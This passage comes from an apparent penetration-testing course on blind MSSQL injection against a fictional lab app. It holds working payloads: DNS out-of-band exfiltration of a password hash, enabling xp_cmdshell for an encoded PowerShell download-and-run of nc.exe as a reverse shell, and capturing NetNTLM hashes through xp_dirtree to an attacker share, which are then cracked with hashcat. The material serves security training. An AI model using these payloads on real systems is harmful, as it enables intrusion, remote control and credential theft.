+<p>We can access its dashboard on port (<code>5380</code>) and login with the default credentials (<code>admin</code>:<code>admin</code>), and then click on <code>Zones</code> and then <code>Add Zone</code>. Then, we can enter any unique domain name we want to receive the requests on, we will use <code>blindsqli.academy.htb</code> in this case, and select it as a <code>Primary Zone</code>:
+<img class="md-image" src="../../assets/media/cb/cb2586ff38864ae3.webp" alt="Add Zone interface with zone name 'blindsql.academy.htb' and options for Primary, Secondary, Stub, and Conditional Forwarder Zone. 'Add' and 'Close' buttons." width="1536" height="628" loading="lazy" decoding="async" data-full="../../assets/media/cb/cb2586ff38864ae3.webp" data-caption="Add Zone interface with zone name 'blindsql.academy.htb' and options for Primary, Secondary, Stub, and Conditional Forwarder Zone. 'Add' and 'Close' buttons."></p>
+<p>Next, we can add an <code>A</code> record that forwards requests to our attack machine IP. We can keep the name as <code>@</code> (wild card to match any sub-domain/record), select the type <code>A</code> (IPv4 DNS record), and set our machine's IP address:
+<img class="md-image" src="../../assets/media/d2/d23304ed482a1c17.webp" alt="Add Record interface with fields for name '@', type 'A', TTL '3600', IPv4 address '10.10.15.2', and options for reverse PTR record. 'Save' and 'Close' buttons." width="1540" height="1122" loading="lazy" decoding="async" data-full="../../assets/media/d2/d23304ed482a1c17.webp" data-caption="Add Record interface with fields for name '@', type 'A', TTL '3600', IPv4 address '10.10.15.2', and options for reverse PTR record. 'Save' and 'Close' buttons."></p>
+<p>As we are using a custom DNS domain and have access to the DNS server logs, we do not need to setup another listener like <code>interact.sh</code> to capture the logs (though it is still an option), and instead we can directly monitor the DNS logs on the DNS web application and search through incoming DNS requests.</p>
+<h2 id="section-10-h2-7" class="anchored">Practical Example</h2>
+<p>Let's try a DNS OOB attack as demonstrated earlier, and see how we can exfiltrate data in action. This time, we will carry the attack on the other (<code>Aunt Maria's Donuts</code>) web app, so that we can show a different example. We will inject one of the payloads mentioned earlier, as follows:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@T</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">1024</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@T</span><span class="hljs-operator">=</span>(<span class="hljs-keyword">SELECT</span> <span class="hljs-number">1234</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">FROM</span> fn_trace_gettable(<span class="hljs-string">'\\'</span><span class="hljs-operator">+</span><span class="hljs-variable">@T</span><span class="hljs-operator">+</span><span class="hljs-string">'.YOUR.DOMAIN\x.trc'</span>,<span class="hljs-keyword">DEFAULT</span>);
+</code></pre></div><p>First, let's carry a test attack to ensure the attacks works as expected, as this is an essential step when performing any blind attack, since it is more difficult to identify potential issues later on. Since we are not interested in doing a <code>Boolean SQL Injection</code> attack, we will not be using <code>AND</code> this time, and will simply inject our above query with a <code>maria';</code>:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">maria<span class="hljs-string">';DECLARE @T VARCHAR(1024); SELECT @T=(SELECT 1234); SELECT * FROM fn_trace_gettable('</span>\\<span class="hljs-string">'+@T+'</span>.blindsqli.academy.htb\x.trc<span class="hljs-string">',DEFAULT);--+-
+</span></code></pre></div><p>Once we send the above query, we should get <code>taken</code> confirming that the query did run correctly:
+<img class="md-image" src="../../assets/media/5d/5dbba380c721704f.webp" alt="Network tool showing HTTP GET request with SQL injection attempt and response indicating status 'taken'." width="1600" height="530" loading="lazy" decoding="async" data-full="../../assets/media/5d/5dbba380c721704f.webp" data-caption="Network tool showing HTTP GET request with SQL injection attempt and response indicating status 'taken'."></p>
+<p>Now, we need to check the DNS logs to confirm that a DNS request was sent with the <code>1234</code> sub-domain. To do so, we will go to the <code>Logs</code> tab in the DNS server, then <code>Query Logs</code>, and finally hit <code>Query</code>. As we can see, we did indeed get a couple of hits with the above data:
+<img class="md-image" src="../../assets/media/5f/5f9b6ace6cd2305c.webp" alt="DNS Server interface showing query logs with filters for app name, order, protocol, and domain. Log entries listed with timestamps and details." width="1600" height="904" loading="lazy" decoding="async" data-full="../../assets/media/5f/5f9b6ace6cd2305c.webp" data-caption="DNS Server interface showing query logs with filters for app name, order, protocol, and domain. Log entries listed with timestamps and details."></p>
+<p>Instead of <code>(SELECT 1234)</code>, we want to capture the password hash of <code>maria</code>. So, we will replace the query defined within <code>@T</code> to the follow:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">SELECT</span> password <span class="hljs-keyword">from</span> users <span class="hljs-keyword">WHERE</span> username<span class="hljs-operator">=</span>"maria";
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> We should always ensure that whatever query we choose only returns <code>1</code> result, or our attack may not work correctly and we would need to <code>concatenate</code> all results into a single string.</p>
+    </div>
+</div>
+<p>Of course, we still need to encode the result, as it may contain non-ASCII characters which would not comply with DNS rules and will break our attack. So, we replace the <code>@T</code> declaration with the following (as shown earlier):</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@T</span> <span class="hljs-type">VARCHAR</span>(MAX); <span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@A</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">63</span>); <span class="hljs-keyword">DECLARE</span> <span class="hljs-variable">@B</span> <span class="hljs-type">VARCHAR</span>(<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@T</span><span class="hljs-operator">=</span><span class="hljs-keyword">CONVERT</span>(<span class="hljs-type">VARCHAR</span>(MAX), <span class="hljs-keyword">CONVERT</span>(<span class="hljs-type">VARBINARY</span>(MAX), password), <span class="hljs-number">1</span>) <span class="hljs-keyword">from</span> users <span class="hljs-keyword">WHERE</span> username<span class="hljs-operator">=</span>"maria"; <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@A</span><span class="hljs-operator">=</span><span class="hljs-built_in">SUBSTRING</span>(<span class="hljs-variable">@T</span>,<span class="hljs-number">3</span>,<span class="hljs-number">63</span>); <span class="hljs-keyword">SELECT</span> <span class="hljs-variable">@B</span><span class="hljs-operator">=</span><span class="hljs-built_in">SUBSTRING</span>(<span class="hljs-variable">@T</span>,<span class="hljs-number">3</span><span class="hljs-operator">+</span><span class="hljs-number">63</span>,<span class="hljs-number">63</span>);
+</code></pre></div><p>Now, we can stack both queries, while also replacing <code>@T</code> in the domain with <code>@A</code> and <code>@B</code>, and our final injection payload will look as follows:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">maria<span class="hljs-string">';DECLARE @T VARCHAR(MAX); DECLARE @A VARCHAR(63); DECLARE @B VARCHAR(63); SELECT @T=CONVERT(VARCHAR(MAX), CONVERT(VARBINARY(MAX), password), 1) from users WHERE username='</span>maria<span class="hljs-string">'; SELECT @A=SUBSTRING(@T,3,63); SELECT @B=SUBSTRING(@T,3+63,63); SELECT * FROM fn_trace_gettable('</span>\\<span class="hljs-string">'+@A+'</span>.<span class="hljs-string">'+@B+'</span>.blindsqli.academy.htb\x.trc<span class="hljs-string">',DEFAULT);--+-
+</span></code></pre></div><p>We run the query, and get <code>taken</code> confirming it executed correctly:
+<img class="md-image" src="../../assets/media/13/1344049ac5da2607.webp" alt="Network tool showing HTTP GET request with complex SQL injection attempt and response indicating status 'taken'." width="1600" height="610" loading="lazy" decoding="async" data-full="../../assets/media/13/1344049ac5da2607.webp" data-caption="Network tool showing HTTP GET request with complex SQL injection attempt and response indicating status 'taken'."></p>
+<p>Finally, we check the DNS logs again, and indeed we do find our encoded result:
+<img class="md-image" src="../../assets/media/10/1005140a508120f6.webp" alt="Log table showing DNS queries with timestamps, client IP, protocol, response type, RCODE, domain, type, and class." width="1600" height="248" loading="lazy" decoding="async" data-full="../../assets/media/10/1005140a508120f6.webp" data-caption="Log table showing DNS queries with timestamps, client IP, protocol, response type, RCODE, domain, type, and class."></p>
+<p>All we need to do now is to decode these values from ASCII hex (after removing the <code>.</code> separating the sub-domains):
+<img class="md-image" src="../../assets/media/a8/a8928cf02b500474.webp" alt="Interface showing text and hex conversion fields with highlighted numeric strings and options for decoding and encoding." width="1600" height="405" loading="lazy" decoding="async" data-full="../../assets/media/a8/a8928cf02b500474.webp" data-caption="Interface showing text and hex conversion fields with highlighted numeric strings and options for decoding and encoding."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Challenge:</b> Try to adapt our earlier scripts to automate this entire process, by automatically splitting the results into as many smaller sub-domains as needed, over multiple requests.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-11" data-section="11"><div class="lesson-kicker">Bagian 11</div><h1>Remote Code Execution<a class="anchor" href="#section-11" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-11-h2-1" class="anchored">Scenario</h2>
+<p>If we have an SQL injection as the <code>sa</code> user, or if our user has the necessary permissions, we can get <code>MSSQL</code> to run <code>arbitrary commands</code> for us. In this section, we'll use the <code>Aunt Maria's Donuts</code> example once again to achieve a reverse shell.</p>
+<h2 id="section-11-h2-2" class="anchored">Verifying Permissions</h2>
+<p>Before anything else, we want to verify if we can use <code>xp_cmdshell</code>. We can check if we are running as <code>sa</code> with the following query:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">IS_SRVROLEMEMBER(<span class="hljs-string">'sysadmin'</span>);
+</code></pre></div><p>The query asks the server if our user has the <code>sysadmin</code> role or not, returning a <code>1</code> if yes, and a <code>0</code> otherwise. In the example of <code>Aunt Maria's Donuts</code>, we can use the following payload:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql">maria<span class="hljs-string">' AND IS_SRVROLEMEMBER('</span>sysadmin<span class="hljs-string">')=1;--
+</span></code></pre></div><p>This should result in a <code>taken</code> status, indicating we have the <code>sysadmin</code> role.</p>
+<p><img class="md-image" src="../../assets/media/90/901a78179972b1d6.webp" alt="JSON viewer showing status: 'taken' with options to save, copy, collapse, and expand." width="956" height="300" loading="lazy" decoding="async" data-full="../../assets/media/90/901a78179972b1d6.webp" data-caption="JSON viewer showing status: 'taken' with options to save, copy, collapse, and expand."></p>
+<h2 id="section-11-h2-3" class="anchored">Enabling xp_cmdshell</h2>
+<p>The procedure which allows us to execute commands is <a href="https://learn.microsoft.com/en-us/sql/relational-databases/system-stored-procedures/xp-cmdshell-transact-sql?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">xp_cmdshell</a>. By default it executes commands as <code>nt service\mssqlserver</code> unless a proxy account is set up.</p>
+<p>Since <code>xp_cmdshell</code> is a target for malicious actors, it is disabled by default in MSSQL. Luckily it isn't hard to enable (if we are running as <code>sa</code>). First, we need to enable <code>advanced options</code>. The commands to do this are:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">EXEC</span> sp_configure <span class="hljs-string">'Show Advanced Options'</span>, <span class="hljs-string">'1'</span>;
+RECONFIGURE;
+</code></pre></div><p>In the case of <code>Aunt Maria's Donuts</code>, the payload will look like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';exec sp_configure '</span><span class="hljs-keyword">show</span> advanced options<span class="hljs-string">','</span><span class="hljs-number">1</span><span class="hljs-string">';reconfigure;--
+</span></code></pre></div><p>URL-Encode, inject, and we should get a regular response from the server if it worked correctly:</p>
+<p><img class="md-image" src="../../assets/media/ed/eddf0164e6980bfc.webp" alt="JSON viewer showing status: 'available' with options to save, copy, collapse, and expand." width="1055" height="248" loading="lazy" decoding="async" data-full="../../assets/media/ed/eddf0164e6980bfc.webp" data-caption="JSON viewer showing status: 'available' with options to save, copy, collapse, and expand."></p>
+<p>Next, we will enable <code>xp_cmdshell</code> (it is an advanced option, so make sure to run this previous query first). The commands are:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">EXEC</span> sp_configure <span class="hljs-string">'xp_cmdshell'</span>, <span class="hljs-string">'1'</span>;
+RECONFIGURE;
+</code></pre></div><p>The payload (before URL-Encoding) is:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';exec sp_configure '</span>xp_cmdshell<span class="hljs-string">','</span><span class="hljs-number">1</span><span class="hljs-string">';reconfigure;--
+</span></code></pre></div><p>And once again a successful injection should return a regular response:</p>
+<p><img class="md-image" src="../../assets/media/ed/eddf0164e6980bfc.webp" alt="JSON viewer showing status: 'available' with options to save, copy, collapse, and expand." width="1055" height="248" loading="lazy" decoding="async" data-full="../../assets/media/ed/eddf0164e6980bfc.webp" data-caption="JSON viewer showing status: 'available' with options to save, copy, collapse, and expand."></p>
+<p>At this point, <code>xp_cmdshell</code> should be enabled, but just to make sure we can <code>ping</code> ourselves a couple of times. The command to do this looks like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">EXEC</span> xp_cmdshell <span class="hljs-string">'ping /n 4 192.168.43.164'</span>;
+</code></pre></div><p>And as a payload like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';exec xp_cmdshell '</span>ping <span class="hljs-operator">/</span>n <span class="hljs-number">4</span> <span class="hljs-number">192.168</span><span class="hljs-number">.43</span><span class="hljs-number">.164</span><span class="hljs-string">';--
+</span></code></pre></div><p>Make sure to start <code>tcpdump</code> on the correct interface "(which would be <code>tun0</code> for Pwnbox)" before running the payload, and you should see <code>4</code> pairs of ICMP request/reply packets:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo tcpdump -i eth0
+tcpdump: verbose output suppressed, use -v[v]... for full protocol decode
+listening on eth0, link-type EN10MB (Ethernet), snapshot length 262144 bytes
+&lt;SNIP&gt;
+07:41:13.167468 IP 192.168.43.156 &gt; 192.168.43.164: ICMP echo request, id 1, seq 6, length 40
+07:41:13.167500 IP 192.168.43.164 &gt; 192.168.43.156: ICMP echo reply, id 1, seq 6, length 40
+07:41:14.218855 IP 192.168.43.156 &gt; 192.168.43.164: ICMP echo request, id 1, seq 7, length 40
+07:41:14.218928 IP 192.168.43.164 &gt; 192.168.43.156: ICMP echo reply, id 1, seq 7, length 40
+07:41:15.190453 IP 192.168.43.156 &gt; 192.168.43.164: ICMP echo request, id 1, seq 8, length 40
+07:41:15.190515 IP 192.168.43.164 &gt; 192.168.43.156: ICMP echo reply, id 1, seq 8, length 40
+07:41:16.209580 IP 192.168.43.156 &gt; 192.168.43.164: ICMP echo request, id 1, seq 9, length 40
+07:41:16.209615 IP 192.168.43.164 &gt; 192.168.43.156: ICMP echo reply, id 1, seq 9, length 40
+&lt;SNIP&gt;
+^C
+29 packets captured
+29 packets received by filter
+0 packets dropped by kernel
+</code></pre></div><p>The website should once again give a regular response.</p>
+<h2 id="section-11-h2-4" class="anchored">Reverse Shell</h2>
+<p>At this point, we have successfully turned our SQLi into RCE. Let's finish off with a proper reverse shell. There are many ways to do this; in this case, we chose to use a Windows <code>netcat</code> binary to run <code>cmd.exe</code> on a connection.</p>
+<p>The (powershell) command we want the server to run looks like this. First, we download <code>nc.exe</code> from our <code>attacker machine</code>, and then we connect to port <code>9999</code> on our <code>attacker machine</code> and run <code>cmd.exe</code>.</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell">(<span class="hljs-built_in">new-object</span> net.webclient).downloadfile(<span class="hljs-string">"http://192.168.43.164/nc.exe"</span>, <span class="hljs-string">"c:\windows\tasks\nc.exe"</span>);
+c:\windows\tasks\nc.exe <span class="hljs-literal">-nv</span> <span class="hljs-number">192.168</span>.<span class="hljs-number">43.164</span> <span class="hljs-number">9999</span> <span class="hljs-literal">-e</span> c:\windows\system32\cmd.exe;
+</code></pre></div><p>To avoid the hassle of quotation marks, <code>encoding</code> PowerShell payloads is prefered. One useful tool to do so is from <a href="https://raikia.com/tool-powershell-encoder/" target="_blank" rel="noopener noreferrer">Raikia's Hub</a>, however, it is known that from time to time it goes offline. As penetration testers, it is important to know how to perform such tasks without relying on any external tools. To encode the payload, we need to first convert it to <code>UTF-16LE</code> (<code>16-bit Unicode Transformation Format Little-Endian</code>) then Base64-encode it. We can use the following Python3 one-liner to encode the payload, replacing <code>PAYLOAD</code> with the actual <code>PowerShell</code> one:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -c 'import base64; print(base64.b64encode((r"""PAYLOAD""").encode("utf-16-le")).decode())'
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -c 'import base64; print(base64.b64encode((r"""(new-object net.webclient).downloadfile("http://192.168.43.164/nc.exe", "c:\windows\tasks\nc.exe"); c:\windows\tasks\nc.exe -nv 192.168.43.164 9999 -e c:\windows\system32\cmd.exe;""").encode("utf-16-le")).decode())'
+
+KABuAGUAdwAtAG8AYgBqAGUAYwB0ACAAbgBlAHQALgB3AGUAYgBjAGwAaQBlAG4AdAApAC4AZABvAHcAbgBsAG8AYQBkAGYAaQBsAGUAKAAiAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADQAMwAuADEANgA0AC8AbgBjAC4AZQB4AGUAIgAsACAAIgBjADoAXAB3AGkAbgBkAG8AdwBzAFwAdABhAHMAawBzAFwAbgBjAC4AZQB4AGUAIgApADsAIABjADoAXAB3AGkAbgBkAG8AdwBzAFwAdABhAHMAawBzAFwAbgBjAC4AZQB4AGUAIAAtAG4AdgAgADEAOQAyAC4AMQA2ADgALgA0ADMALgAxADYANAAgADkAOQA5ADkAIAAtAGUAIABjADoAXAB3AGkAbgBkAG8AdwBzAFwAcwB5AHMAdABlAG0AMwAyAFwAYwBtAGQALgBlAHgAZQA7AA==
+</code></pre></div><p>With the encoded payload, we need to pass it to <code>powershell</code>, setting the <code>Execution Policy</code> to <code>bypass</code> along with the <code>-enc</code> (<code>encoded</code>) flag. The command we will want the server to execute becomes:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">exec</span> xp_cmdshell <span class="hljs-string">'powershell -exec bypass -enc KABuAGUAdwAtAG8AYgBqAGUAYwB0ACAAbgBlAHQALgB3AGUAYgBjAGwAaQBlAG4AdAApAC4AZABvAHcAbgBsAG8AYQBkAGYAaQBsAGUAKAAiAGgAdAB0AHAAOgAvAC8AMQA5ADIALgAxADYAOAAuADQAMwAuADEANgA0AC8AbgBjAC4AZQB4AGUAIgAsACAAIgBjADoAXAB3AGkAbgBkAG8AdwBzAFwAdABhAHMAawBzAFwAbgBjAC4AZQB4AGUAIgApADsAIABjADoAXAB3AGkAbgBkAG8AdwBzAFwAdABhAHMAawBzAFwAbgBjAC4AZQB4AGUAIAAtAG4AdgAgADEAOQAyAC4AMQA2ADgALgA0ADMALgAxADYANAAgADkAOQA5ADkAIAAtAGUAIABjADoAXAB3AGkAbgBkAG8AdwBzAFwAcwB5AHMAdABlAG0AMwAyAFwAYwBtAGQALgBlAHgAZQA7AA=='</span>
+</code></pre></div><p>Before we run the command, we need to download and host <code>nc.exe</code> on our machine for the server to download. You can download a compiled version from <a href="https://github.com/int0x33/nc.exe" target="_blank" rel="noopener noreferrer">here</a>. Put it in any directory and then start a temporary <code>HTTP</code> server on port <code>80</code> with Python like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 -m http.server 80
+Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...
+</code></pre></div><p>Once the HTTP server is listening, start a netcat listener with <code>nc -nvlp 9999</code> and inject the payload! We should get a reverse (<code>cmd</code>) shell.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -nvlp 9999
+Ncat: Version 7.93 ( https://nmap.org/ncat )
+Ncat: Listening on :::9999
+Ncat: Listening on 0.0.0.0:9999
+Ncat: Connection from 192.168.43.156.
+Ncat: Connection from 192.168.43.156:58085.
+Microsoft Windows [Version 10.0.19043.1826]
+(c) Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32&gt;
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: If you prefer using powershell, you can of course have `nc.exe` run it instead of `cmd.exe` by using a command like <code>cmd
+nc.exe -nv 192.168.43.164 9999 -e C:\Windows\System32\WindowsPowershell\v1.0\powershell.exe</code></p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Leaking NetNTLM Hashes<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-12-h2-1" class="anchored">Capturing the Hash</h2>
+<p>It's not uncommon for database administrators to set up service accounts for <code>MSSQL</code> to be able to access <code>network shares</code>. If this is the case, and we have found an SQL injection, we should be able to capture NetNTLM credentials and possibly crack them.</p>
+<p>Basically, we will coerce the SQL server into trying to access an SMB share we control and capture the credentials. There are a couple of ways to do this, one of which is to use <a href="https://github.com/lgandx/Responder" target="_blank" rel="noopener noreferrer">Responder</a>. Let's clone the GitHub repository locally and enter the folder.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">git clone https://github.com/lgandx/Responder
+Cloning into 'Responder'...
+remote: Enumerating objects: 2153, done.
+remote: Counting objects: 100% (578/578), done.
+remote: Compressing objects: 100% (295/295), done.
+remote: Total 2153 (delta 337), reused 431 (delta 279), pack-reused 1575
+Receiving objects: 100% (2153/2153), 2.49 MiB | 1.54 MiB/s, done.
+Resolving deltas: 100% (1363/1363), done.
+</code></pre></div><p>Next, start <code>Responder</code> listening on the VPN network interface. <code>Make sure the SMB server says [ON]</code>. If it doesn't, modify <code>Responder.conf</code> in the same directory and change the line <code>SMB = Off</code> to <code>SMB = On</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo python3 Responder.py -I eth0
+                                         __
+  .----.-----.-----.-----.-----.-----.--|  |.-----.----.
+  |   _|  -__|__ --|  _  |  _  |     |  _  ||  -__|   _|
+  |__| |_____|_____|   __|_____|__|__|_____||_____|__|
+                   |__|
+&lt;SNIP&gt;
+    SMB server                 [ON]
+    Kerberos server            [ON]
+    SQL server                 [ON]
+    FTP server                 [ON]
+    IMAP server                [ON]
+    POP3 server                [ON]
+    SMTP server                [ON]
+    DNS server                 [ON]
+    LDAP server                [ON]
+    RDP server                 [ON]
+    DCE-RPC server             [ON]
+    WinRM server               [ON]
+    SNMP server                [OFF]
+&lt;SNIP&gt;
+</code></pre></div><p>With <code>Responder</code> up and running, we can work on the SQL payload. The query we want to run is:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-keyword">EXEC</span> master..xp_dirtree <span class="hljs-string">'\\&lt;ATTACKER_IP&gt;\myshare'</span>, <span class="hljs-number">1</span>, <span class="hljs-number">1</span>;
+</code></pre></div><p>This will attempt to list out the contents of the SMB share <code>myshare</code>, which requires authenticating (sending the NetNTLM hash).</p>
+<p>We can practice this against <code>Aunt Maria's Donuts</code>. The payload we will have to use then looks like this:</p>
+<div class="code-block"><div class="code-head"><span>sql</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-sql"><span class="hljs-string">';EXEC master..xp_dirtree '</span>\\<span class="hljs-operator">&lt;</span>ATTACKER_IP<span class="hljs-operator">&gt;</span>\myshare<span class="hljs-string">', 1, 1;--
+</span></code></pre></div><p>Running the payload against <code>api/check-username.php</code> should return a regular response from the server.</p>
+<p><img class="md-image" src="../../assets/media/78/78485ffecf97350e.webp" alt="JSON viewer showing status: 'available' with options to save, copy, collapse, and expand." width="1055" height="290" loading="lazy" decoding="async" data-full="../../assets/media/78/78485ffecf97350e.webp" data-caption="JSON viewer showing status: 'available' with options to save, copy, collapse, and expand."></p>
+<p>If we check <code>Responder</code> however, we should now see a NetNTLM hash from <code>SQL01\jason</code>.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo responder -vI eth0
+                                         __
+  .----.-----.-----.-----.-----.-----.--|  |.-----.----.
+  |   _|  -__|__ --|  _  |  _  |     |  _  ||  -__|   _|
+  |__| |_____|_____|   __|_____|__|__|_____||_____|__|
+                   |__|
+&lt;SNIP&gt;
+[+] Listening for events...
+[SMB] NTLMv2-SSP Client   : 192.168.43.156
+[SMB] NTLMv2-SSP Username : SQL01\jason
+[SMB] NTLMv2-SSP Hash     : jason::SQL01:bd7f162c24a39a0f:94DF80C5ABBA&lt;SNIP&gt;000000000
+&lt;SNIP&gt;
+</code></pre></div><h2 id="section-12-h2-2" class="anchored">Extra: Cracking the Hash</h2>
+<p>If the user (whose hash we captured) uses a weak password, we may be able to crack it. We can use <a href="https://hashcat.net/hashcat/" target="_blank" rel="noopener noreferrer">hashcat</a> with the mode <code>5600</code> like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">hashcat -m 5600 &lt;hash&gt; &lt;wordlist&gt;
+</code></pre></div><p>In this case, we can input the <code>hash</code> we captured and use <code>rockyou.txt</code> as the wordlist to crack the password:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">hashcat -m 5600 'jason::SQL01:bd7f162c24a39a0f:94DF80C5ABB&lt;SNIP&gt;000000' /usr/share/wordlists/rockyou.txt
+hashcat (v6.2.6) starting
+
+&lt;SNIP&gt;
+
+jason::SQL01:bd7f162c24a39a0f:94DF80C5ABB&lt;SNIP&gt;000000:&lt;SNIP&gt;
+                                                          
+Session..........: hashcat
+Status...........: Cracked
+Hash.Mode........: 5600 (NetNTLMv2)
+Hash.Target......: JASON::SQL01:bd7f162c24a39a0f:94df80c5abb...000000
+Time.Started.....: Wed Dec 14 08:29:13 2022 (10 secs)
+Time.Estimated...: Wed Dec 14 08:29:23 2022 (0 secs)
+Kernel.Feature...: Pure Kernel
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+<span class="hljs-meta prompt_">Speed.#</span><span class="language-bash">1.........:  1098.3 kH/s (1.17ms) @ Accel:512 Loops:1 Thr:1 Vec:8</span>
+Recovered........: 1/1 (100.00%) Digests (total), 1/1 (100.00%) Digests (new)
+Progress.........: 10829824/14344385 (75.50%)
+Rejected.........: 0/10829824 (0.00%)
+Restore.Point....: 10827776/14344385 (75.48%)
+<span class="hljs-meta prompt_">Restore.Sub.#</span><span class="language-bash">1...: Salt:0 Amplifier:0-1 Iteration:0-1</span>
+Candidate.Engine.: Device Generator
+<span class="hljs-meta prompt_">Candidates.#</span><span class="language-bash">1....: Memphis~11 -&gt; Meangirls7</span>
+<span class="hljs-meta prompt_">Hardware.Mon.#</span><span class="language-bash">1..: Util: 69%</span>
+
+Started: Wed Dec 14 08:29:12 2022
+Stopped: Wed Dec 14 08:29:24 2022
+</code></pre></div></div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>File Read<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><h2 id="section-13-h2-1" class="anchored">Theory</h2>
+<p>If we have the correct permissions, we can <code>read files</code> via an <code>(MS)SQL injection</code>. To do so we can use the <a href="https://learn.microsoft.com/en-us/sql/t-sql/functions/openrowset-transact-sql?view=sql-server-ver16" target="_blank" rel="noopener noreferrer">OPENROWSET</a> function with a <code>bulk</code> operation.</p>
